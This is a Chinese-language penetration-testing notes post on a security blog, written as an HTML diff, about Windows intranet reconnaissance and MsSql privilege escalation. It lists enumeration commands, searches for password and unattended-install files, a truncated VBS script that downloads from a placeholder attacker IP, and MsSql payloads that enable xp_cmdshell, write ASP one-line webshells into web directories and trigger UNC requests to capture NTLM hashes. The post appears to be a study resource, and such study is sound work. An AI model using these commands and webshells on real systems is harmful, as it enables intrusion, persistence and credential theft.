@@ -1,0 +1,556 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介最近开始接触windows内网渗透相关的知识, 暂定路线是单主机渗透提权、域渗透; 本文记录windows的信息收集 本文整理搜集到的windows内网渗透相关的一些知识, 后续将这些知识进行沉淀.">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Pentesting Test in Windows">
+<meta property="og:url" content="https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介最近开始接触windows内网渗透相关的知识, 暂定路线是单主机渗透提权、域渗透; 本文记录windows的信息收集 本文整理搜集到的windows内网渗透相关的一些知识, 后续将这些知识进行沉淀.">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF/alwaysinstallelasted_gpedit.png">
+<meta property="og:image" content="https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF/alwaysinstallelasted_regedit.png">
+<meta property="article:published_time" content="2019-04-22T14:20:59.000Z">
+<meta property="article:modified_time" content="2026-12-02T14:01:51.812Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="MS-Sql">
+<meta property="article:tag" content="信息收集">
+<meta property="article:tag" content="pass the hash">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF/alwaysinstallelasted_gpedit.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF.html","path":"windows内网渗透思路.html","title":"Pentesting Test in Windows"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Pentesting Test in Windows | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">文章目录</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#0x10-MsSql-Escalate-Privilege"><span class="nav-number">1.1.</span> <span class="nav-text">0x10 MsSql Escalate Privilege</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#MsSql%E5%9F%BA%E6%9C%AC%E6%93%8D%E4%BD%9C"><span class="nav-number">1.1.1.</span> <span class="nav-text">MsSql基本操作</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%8F%82%E8%80%83%E6%96%87%E7%AB%A0"><span class="nav-number">1.1.2.</span> <span class="nav-text">参考文章</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x20-%E5%86%85%E6%A0%B8"><span class="nav-number">1.2.</span> <span class="nav-text">0x20 内核</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x21-%E6%9C%8D%E5%8A%A1"><span class="nav-number">1.3.</span> <span class="nav-text">0x21 服务</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%B8%8D%E5%B8%A6%E5%BC%95%E5%8F%B7%E7%9A%84%E6%9C%8D%E5%8A%A1%E8%B7%AF%E5%BE%84"><span class="nav-number">1.3.1.</span> <span class="nav-text">不带引号的服务路径</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%B8%8D%E5%AE%89%E5%85%A8%E7%9A%84%E6%9C%8D%E5%8A%A1%E6%9D%83%E9%99%90"><span class="nav-number">1.3.2.</span> <span class="nav-text">不安全的服务权限</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x22-dll"><span class="nav-number">1.4.</span> <span class="nav-text">0x22. dll</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#dll%E5%8A%AB%E6%8C%81"><span class="nav-number">1.4.1.</span> <span class="nav-text">dll劫持</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#2-dll%E6%B3%A8%E5%85%A5"><span class="nav-number">1.4.2.</span> <span class="nav-text">2.dll注入</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x23-%E6%B3%A8%E5%86%8C%E8%A1%A8"><span class="nav-number">1.5.</span> <span class="nav-text">0x23 注册表</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x24-%E8%AE%A1%E5%88%92%E4%BB%BB%E5%8A%A1-Administrator-to-SYSTEM"><span class="nav-number">1.6.</span> <span class="nav-text">0x24 计划任务(Administrator to SYSTEM)</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x25-%E6%96%87%E4%BB%B6"><span class="nav-number">1.7.</span> <span class="nav-text">0x25. 文件</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%BB%8E%E6%B5%8F%E8%A7%88%E5%99%A8%E6%96%87%E4%BB%B6%E4%B8%AD%E6%8F%90%E5%8F%96%E5%87%AD%E8%AF%81"><span class="nav-number">1.7.1.</span> <span class="nav-text">从浏览器文件中提取凭证</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%BB%8E%E8%BF%9C%E6%8E%A7%E5%B7%A5%E5%85%B7%E4%B8%AD%E6%8F%90%E5%8F%96%E5%87%AD%E8%AF%81"><span class="nav-number">1.7.2.</span> <span class="nav-text">从远控工具中提取凭证</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%BB%84%E7%AD%96%E7%95%A5%E9%A6%96%E9%80%89%E9%A1%B9%E6%96%87%E4%BB%B6"><span class="nav-number">1.7.3.</span> <span class="nav-text">组策略首选项文件</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Windows%E5%AF%86%E9%92%A5%E6%96%87%E4%BB%B6"><span class="nav-number">1.7.4.</span> <span class="nav-text">Windows密钥文件</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#0x26-%E9%94%99%E8%AF%AF%E9%85%8D%E7%BD%AE"><span class="nav-number">1.8.</span> <span class="nav-text">0x26 错误配置</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#AlwaysInstallElevated"><span class="nav-number">1.8.1.</span> <span class="nav-text">AlwaysInstallElevated</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%8F%82%E8%80%83%E6%96%87%E7%AB%A0-1"><span class="nav-number">1.8.2.</span> <span class="nav-text">参考文章</span></a></li></ol></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/windows%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F%E6%80%9D%E8%B7%AF.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Pentesting Test in Windows | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Pentesting Test in Windows
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-04-22 22:20:59" itemprop="dateCreated datePublished" datetime="2019-04-22T22:20:59+08:00">2019-04-22</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/" itemprop="url" rel="index"><span itemprop="name">安全研究</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>最近开始接触windows内网渗透相关的知识, 暂定路线是单主机渗透提权、域渗透; 本文记录windows的信息收集</p>
+<p>本文整理搜集到的windows内网渗透相关的一些知识, 后续将这些知识进行沉淀.</p>
+<span id="more"></span>
+<h2 id="文章目录"><a href="#文章目录" class="headerlink" title="文章目录"></a>文章目录</h2><ul>
+<li>信息收集</li>
+<li>服务利用</li>
+<li>权限提升</li>
+</ul>
+<blockquote>
+<p>零、信息收集</p>
+</blockquote>
+<p><strong>1.系统信息</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 查看系统版本</span></span><br><span class="line">$ systeminfo|findstr /B /C:<span class="string">&quot;OS 名称&quot;</span> /C:<span class="string">&quot;OS 版本&quot;</span></span><br><span class="line">$ systeminfo|findstr /B /C:<span class="string">&quot;OS Name&quot;</span> /C:<span class="string">&quot;OS Version&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment">#cpu_type</span></span><br><span class="line">$ <span class="built_in">echo</span> %PROCESSOR_ARCHITECTURE%</span><br></pre></td></tr></table></figure>
+
+<p><strong>2.网络信息</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 查路由表</span></span><br><span class="line">$ route <span class="built_in">print</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 查arp缓存</span></span><br><span class="line">$ arp -A</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查防火墙规则</span></span><br><span class="line">$ netstat -ano</span><br><span class="line">$ netsh firewall show config</span><br><span class="line">$ netsh firewall show state</span><br><span class="line">``</span><br><span class="line"></span><br><span class="line">**3.应用程序及服务**</span><br><span class="line">```bash</span><br><span class="line"><span class="comment"># 查计划任务</span></span><br><span class="line">$ schtasks /QUERY /fo LIST /v</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查服务进程ID</span></span><br><span class="line">$ tasklist /svc</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查安装的驱动</span></span><br><span class="line">$ driverquery</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查看安装的程序和版本信息</span></span><br><span class="line">$ wmic product list brief</span><br><span class="line">$ wmic process list brief</span><br><span class="line">$ wmic startup list brief</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查看.msi程序的执行权限</span></span><br><span class="line">$ reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</span><br><span class="line">$ reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查看是否有setuid和setgid</span></span><br><span class="line">$ reg query HKEY_Local_Machine\System\CurrentControlSet\Services\NfsSvr\Parameters\SafeSetUidGidBits</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查看安装丙丁和时间信息</span></span><br><span class="line">$ wmic qfe get Caption,Description,HotFixID,InstalledOn</span><br><span class="line"></span><br><span class="line"><span class="comment"># wmic qfe get Caption,Description,HotFixID,InstalledOn | findstr /C:&quot;KBxxxxxxx&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>4.敏感数据和目录</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 查找硬编码文件</span></span><br><span class="line">$ <span class="built_in">cd</span> /</span><br><span class="line">$ <span class="built_in">dir</span> /b/s password.txt</span><br><span class="line">$ <span class="built_in">dir</span> /b/s config.*</span><br><span class="line">$ findstr /si password *.xml *.ini *.txt</span><br><span class="line">$ find /si login *.xml *.ini *.txt</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查找无人值守安装文件</span></span><br><span class="line">C:\sysprep.inf</span><br><span class="line">C:\sysprep\sysprep.xml</span><br><span class="line">C:\Windows\Panther\Unattend\Unattended.xml</span><br><span class="line">C:\Windows\Panther\Unattended.xml</span><br></pre></td></tr></table></figure>
+
+<p><strong>5.文件系统</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># python执行os命令</span></span><br><span class="line">$ import os; os.system(<span class="string">&quot;cmd /c &#123;command here&#125;&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 查看文件是否可写</span></span><br><span class="line">$ <span class="built_in">dir</span> /a-r-d /s /b</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用copy con命令创建ftp会话</span></span><br><span class="line">$ copy con ftp.bat</span><br><span class="line">ftp <span class="comment"># 输入执行会话名称，按回车到下一行，之后按CTRL+Z结束编辑，再按回车退出</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 文件上传脚本</span></span><br><span class="line">downloadfile.vbs </span><br><span class="line"></span><br><span class="line"><span class="comment">#Set your settings</span></span><br><span class="line">strFileURL = <span class="string">&quot;http://&#123;YOUR_IP&#125;/&#123;FILE_NAME.EXT&#125;&quot;</span></span><br><span class="line">strHDLocation = <span class="string">&quot;c:\\&#123;FILE_NAME.EXT&#125;&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment">#Fetch the file</span></span><br><span class="line">Set objXMLHTTP = CreateObject(<span class="string">&quot;MSXML2.XMLHTTP&quot;</span>)</span><br><span class="line">objXMLHTTP.open <span class="string">&quot;GET&quot;</span>, strFileURL, <span class="literal">false</span></span><br><span class="line">objXMLHTTP.send()</span><br><span class="line">If objXMLHTTP.Status = 200 Then</span><br><span class="line">Set objADOStream = CreateObject(<span class="string">&quot;ADODB.Stream&quot;</span>)</span><br><span class="line">objADOStream.Open</span><br><span class="line">objADOStream.Type = 1 <span class="string">&#x27;adTypeBinary</span></span><br><span class="line"><span class="string">objADOStream.Write objXMLHTTP.ResponseBody</span></span><br><span class="line"><span class="string">objADOStream.Position = 0 &#x27;</span>Set the stream position to the start</span><br><span class="line">Set objFSO = Createobject(<span class="string">&quot;Scriptin</span></span><br><span class="line"><span class="string"># 未完..</span></span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>一、服务利用</p>
+</blockquote>
+<ul>
+<li>0x10 MsSql</li>
+<li>0x11 SMB</li>
+</ul>
+<p>本小节将持续更新…</p>
+<h3 id="0x10-MsSql-Escalate-Privilege"><a href="#0x10-MsSql-Escalate-Privilege" class="headerlink" title="0x10 MsSql Escalate Privilege"></a>0x10 MsSql Escalate Privilege</h3><p>进入数据库后, 考虑从数据库中搜集信息、读数据库服务器上的操作系统文件进行信息收集、写文件插入WEB木马或覆盖计划任务、执行操作系统命令收集信息、利用存储过程与UNC获取NTLM Hash进行横向渗透等。<br>MsSql目前为止最新版本为2017。</p>
+<blockquote>
+<p>预备知识</p>
+</blockquote>
+<ol>
+<li>SqlServer自带默认数据库：master、tempdb、model、msdb，还有两个实例数据库：Northwind、pubs</li>
+<li>数据库登陆方式分为windows用户认证和数据库用户认证</li>
+<li>数据库文件后缀为mdf, 如：msdb.mdf; 日志文件后缀为ldf, 如：msdb.ldf</li>
+<li>只有在sysadmin权限下才可以使用存储过程xp_cmdshell; mssql 2000中, xp_cmdshell默认开启; mssql 2005及以上, 存储过程xp_cmdshell默认禁用;</li>
+</ol>
+<h4 id="MsSql基本操作"><a href="#MsSql基本操作" class="headerlink" title="MsSql基本操作"></a>MsSql基本操作</h4><p><strong>1.xp_cmdshell开启与关闭</strong><br>MsSql执行操作系统命令主要依赖于xp_cmdshell存储过程, 在MsSql 2005及以上的数据库中xp_cmdshell默认被禁用, 所以需要掌握开启xp_cmdshell的语法;</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">--开启xp_cmdshell</span></span><br><span class="line"><span class="keyword">EXEC</span> sp_configure <span class="string">&#x27;show advanced options&#x27;</span>,<span class="number">1</span></span><br><span class="line">RECONFIGURE</span><br><span class="line"></span><br><span class="line"><span class="keyword">EXEC</span> sp_configure <span class="string">&#x27;xp_cmdshell&#x27;</span>,<span class="number">1</span></span><br><span class="line">RECONFIGURE</span><br><span class="line"></span><br><span class="line"><span class="comment">--关闭xp_cmdshell</span></span><br><span class="line"><span class="keyword">EXEC</span> sp_configure <span class="string">&#x27;show advanced options&#x27;</span>,<span class="number">1</span></span><br><span class="line">RECONFIGURE</span><br><span class="line"></span><br><span class="line"><span class="keyword">EXEC</span> sp_configure <span class="string">&#x27;xp_cmdshell&#x27;</span>,<span class="number">0</span></span><br><span class="line">RECONFIGURE</span><br></pre></td></tr></table></figure>
+
+<p><strong>2. 数据搜索</strong><br>mssql数据搜索的内容互联网上已经有一份完整的cheat-sheet, 参考cheatsheet: <a target="_blank" rel="noopener" href="http://pentestmonkey.net/cheat-sheet/sql-injection/mssql-sql-injection-cheat-sheet">mssql-sql-injection-cheat-sheet</a>即可完成这些工作.</p>
+<p><strong>3. 操作文件系统</strong></p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">--读文件到数据表然后查看</span></span><br><span class="line"><span class="keyword">CREATE TABLE</span> mydata (line <span class="type">varchar</span>(<span class="number">8000</span>));</span><br><span class="line">BULK <span class="keyword">INSERT</span> mydata <span class="keyword">FROM</span> ‘c:boot.ini’;</span><br><span class="line"><span class="keyword">DROP</span> <span class="keyword">TABLE</span> mydata;</span><br><span class="line"></span><br><span class="line"><span class="comment">--sp_makewebtask写文件到服务器</span></span><br><span class="line"><span class="keyword">exec</span> sp_makewebtask <span class="string">&#x27;c:\www\testwr.asp&#x27;</span>,<span class="string">&#x27;select&#x27;&#x27;&lt;%execute(request(&quot;SB&quot;))%&gt;&#x27;&#x27; &#x27;</span></span><br><span class="line"><span class="keyword">exec</span> sp_makewebtask <span class="string">&#x27;c:\www\testwri.asp&#x27;</span>,<span class="string">&#x27;select&#x27;&#x27;&lt;%execute(request(&quot;SB&quot;))%&gt;&#x27;&#x27; &#x27;</span></span><br><span class="line"><span class="comment">--xp_cmdshell写文件</span></span><br><span class="line"><span class="keyword">exec</span> master..xp_cmdshell <span class="string">&#x27;echo ^&lt;%eval request(&quot;pass&quot;)%^&gt; &gt;c:\www\update.asp&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment">--xp_subdirs查看目录(只有目录没有文件)</span></span><br><span class="line"><span class="keyword">exec</span> master.dbo.xp_subdirs <span class="string">&#x27;c:\www\&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment">--xp_dirtree查看目录和文件</span></span><br><span class="line"><span class="keyword">EXEC</span> master.sys.xp_dirtree ‘\\<span class="number">10.10</span><span class="number">.10</span><span class="number">.154</span>\myshare’</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+
+<p><strong>4. 执行操作系统命令</strong><br>xp_cmdshell存储过程是执行操作系统命令的首选, 它依赖于xplog70.dll, 如果xp_cmdshell被禁用且xplog70.dll文件被删除, 则考虑利用其它方式执行操作系统命令, 如job。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">EXEC xp_cmdshell ‘net user’;</span><br></pre></td></tr></table></figure>
+
+
+<p><strong>5. 限制条件下的渗透测试</strong></p>
+<p><strong>当删除xp_cmdshell并删除必要的DLL时，如何执行OS命令</strong><br>1.xplog70.dll文件存在</p>
